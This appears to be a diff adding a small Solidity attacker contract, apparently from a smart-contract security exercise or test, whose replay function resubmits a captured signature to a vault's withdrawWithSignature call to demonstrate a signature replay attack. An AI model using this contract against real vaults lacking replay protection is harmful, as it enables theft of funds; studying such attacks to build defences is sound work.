@@ -1,0 +1,18 @@
+// SPDX-License-Identifier: UNLICENSED
+pragma solidity ^0.8.13;
+
+interface ISignatureWithdrawal {
+    function withdrawWithSignature(address payable recipient, uint256 amount, uint8 v, bytes32 r, bytes32 s) external;
+}
+
+contract SignatureReplayAttacker {
+    ISignatureWithdrawal public vault;
+
+    constructor(ISignatureWithdrawal _vault) {
+        vault = _vault;
+    }
+
+    function replay(address payable recipient, uint256 amount, uint8 v, bytes32 r, bytes32 s) external {
+        vault.withdrawWithSignature(recipient, amount, v, r, s);
+    }
+}
